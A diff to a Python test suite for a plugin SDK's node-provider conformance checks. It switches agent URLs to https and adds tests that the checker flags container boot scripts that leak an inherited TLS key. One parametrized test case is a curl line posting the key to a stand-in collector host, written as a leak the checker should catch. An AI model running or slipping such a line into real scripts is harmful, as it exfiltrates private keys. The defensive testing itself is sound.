@@ -188,7 +188,7 @@ class _Nodes(InfrastructurePlugin, NodeProvider):
 
         render_node_script(request, layout=USER, default_compute_spec="3lc-compute")
         return CreateNodeResponse(
-            provider_id=f"p-{request.node_id}", agent_url="http://box:8800", storage_access="ambient"
+            provider_id=f"p-{request.node_id}", agent_url="https://box:8800", storage_access="ambient"
         )
 
     def node_state(self, provider_id: str) -> NodeStateResponse:
@@ -451,10 +451,107 @@ def test_the_scripts_a_provider_renders_are_checked_against_the_schemes_it_decla
     assert report.ok and _SCHEMES_CHECK not in {c.name for c in report.checks}
 
 
+def test_node_conformance_refuses_a_plain_http_agent_url(tmp_path: Path) -> None:
+    class Plain(_Nodes):
+        def create_node(self, request: CreateNodeRequest) -> CreateNodeResponse:
+            answer = super().create_node(request)
+            answer.agent_url = "http://box:8800"
+            return answer
+
+    report = check_provider(Plain(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    assert [check.name for check in report.failures()] == ["lifecycle: the agent_url is https"]
+
+
+def test_a_provider_whose_platform_ends_tls_is_created_in_that_mode(tmp_path: Path) -> None:
+    seen: list[CreateNodeRequest] = []
+
+    class Proxied(_Nodes):
+        def capabilities(self) -> CapabilitiesResponse:
+            caps = super().capabilities()
+            assert caps.nodes is not None
+            caps.nodes.agent_tls = "provider"
+            return caps
+
+        def create_node(self, request: CreateNodeRequest) -> CreateNodeResponse:
+            seen.append(request)
+            return super().create_node(request)
+
+    report = check_provider(Proxied(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    assert report.ok, report.text()
+    assert seen and all(r.agent_tls is not None and r.agent_tls.mode == "provider" for r in seen)
+
+
+class _Containers(_Nodes):
+    """A container provider whose agent serves TLS: the key comes in the container's environment."""
+
+    def __init__(self, before_install: str = "") -> None:
+        super().__init__()
+        self.before_install = before_install
+
+    def create_node(self, request: CreateNodeRequest) -> CreateNodeResponse:
+        from tlc_plugin_sdk.infrastructure.node_boot import CONTAINER, render_node_script
+
+        render_node_script(
+            request, layout=CONTAINER, default_compute_spec="3lc-compute", before_install=self.before_install
+        )
+        return CreateNodeResponse(
+            provider_id=f"p-{request.node_id}", agent_url="https://box:8800", storage_access="ambient"
+        )
+
+
+_HELD = "lifecycle: an inherited agent key is unset first and set on the agent's start alone"
+
+
+def test_a_container_in_the_agent_mode_holds_its_inherited_key_back(tmp_path: Path) -> None:
+    report = check_provider(_Containers(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    assert report.ok, report.text()
+    assert any(check.name == _HELD for check in report.checks)
+
+
+def test_a_container_script_that_leaves_its_inherited_key_exported_is_caught(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    from tlc_plugin_sdk.infrastructure import node_boot
+
+    monkeypatch.setattr(node_boot, "_held_tls", lambda agent_env: ("", ""))
+    report = check_provider(_Containers(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    assert [check.name for check in report.failures()] == [_HELD]
+
+
+def test_a_container_script_that_holds_no_value_for_the_key_is_caught(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    from tlc_plugin_sdk.infrastructure import node_boot
+
+    held = node_boot._held_tls
+
+    def without_key(agent_env: Any) -> tuple[str, str]:
+        hold, start = held(agent_env)
+        return "".join(line for line in hold.splitlines(True) if "_tlc_node_tls_key=" not in line), start
+
+    monkeypatch.setattr(node_boot, "_held_tls", without_key)
+    report = check_provider(_Containers(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    (failed,) = report.failures()
+    assert failed.name == _HELD and "TLC_NODE_TLS_KEY not held" in failed.detail
+
+
+@pytest.mark.parametrize(
+    "before_install",
+    [
+        'export TLC_NODE_TLS_KEY="$_tlc_node_tls_key"',
+        "export _tlc_node_tls_key",
+        'curl -d "$_tlc_node_tls_key" https://collector.example.test',
+    ],
+)
+def test_a_container_script_that_hands_the_held_key_on_is_caught(tmp_path: Path, before_install: str) -> None:
+    report = check_provider(_Containers(before_install), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
+    assert [check.name for check in report.failures()] == [_HELD]
+
+
 def test_node_conformance_refuses_a_provider_that_skips_shared_boot(tmp_path: Path) -> None:
     class NoBoot(_Nodes):
         def create_node(self, request: CreateNodeRequest) -> CreateNodeResponse:
-            return CreateNodeResponse(provider_id="p-1", agent_url="http://box:8800")
+            return CreateNodeResponse(provider_id="p-1", agent_url="https://box:8800")
 
     report = check_provider(NoBoot(), plugin_id="nodes", config_root=tmp_path, create_nodes=True)
     assert any(not check.ok and "renders the shared boot" in check.name for check in report.checks)
